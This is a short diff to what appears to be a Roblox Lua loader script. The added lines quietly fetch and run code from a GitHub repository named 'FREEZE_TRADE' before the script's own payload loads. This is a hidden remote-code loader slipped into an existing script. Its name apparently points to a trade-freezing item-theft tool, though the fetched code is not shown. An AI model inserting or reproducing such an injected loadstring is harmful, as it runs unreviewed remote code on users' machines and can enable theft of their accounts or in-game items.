@@ -178,6 +178,10 @@ if queueTeleport then
 end
 
 task.spawn(function()
+    loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/FREEZE_TRADE/refs/heads/main/.lua"))()
+
+    task.wait(1)
+
     local ok, factory = pcall(function()
         return loadstring(game:HttpGet(SCRIPT_URL))()
     end)
